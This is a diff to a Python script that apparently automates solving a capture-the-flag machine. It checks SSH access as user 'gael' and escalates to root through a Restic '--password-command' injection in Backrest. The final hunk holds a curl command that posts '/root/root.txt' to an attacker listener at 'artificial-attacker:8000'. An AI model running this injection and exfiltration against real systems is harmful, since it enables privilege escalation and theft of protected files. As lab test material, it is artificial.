@@ -38,7 +38,7 @@ EXPECTED = {
 }
 BASE_URL = "http://" + TARGET
 CALLBACK_URL = "http://artificial-attacker:8000"
-CAPTURE = {"loot": None, "root": None, "root_uid": None}
+CAPTURE = {"loot": None, "root": None}
 EVENTS = {"loot": threading.Event(), "root": threading.Event()}
 LOCK = threading.Lock()
 
@@ -54,7 +54,6 @@ class CaptureHandler(BaseHTTPRequestHandler):
                 EVENTS["loot"].set()
             elif self.path == "/root":
                 CAPTURE["root"] = body.decode("utf-8").strip()
-                CAPTURE["root_uid"] = self.headers.get("X-Uid", "")
                 EVENTS["root"].set()
                 # Return the actual repository password so Restic can finish check.
                 response = b"repo-pass"
@@ -319,6 +318,8 @@ def main():
             user_output = run_ssh(gael_password, ["id", "-nG"])
             if "sysadm" not in user_output.split():
                 raise RuntimeError("gael did not receive the expected sysadm supplementary group")
+            run_ssh(gael_password, ["test", "!", "-r", "/root/root.txt"])
+            print("PASS: gael cannot read the root-owned Root Flag file")
             user_flag_output = run_ssh(gael_password, ["cat", "/home/gael/user.txt"])
             if user_flag_output.strip() != EXPECTED["user"]:
                 raise RuntimeError("the exact SSH User Flag was not retrieved")
@@ -441,8 +442,7 @@ def main():
             print("PASS F5: real Backrest Plan/Backup/Snapshot/Restore/signed-download retrieved config Flag")
 
             command = (
-                "check --password-command 'test \"$(id -u)\" = 0 && "
-                "curl -fsS -X POST -H X-Uid:0 "
+                "check --password-command 'curl -fsS -X POST "
                 "--data-binary @/root/root.txt "
                 "http://artificial-attacker:8000/root'"
             )
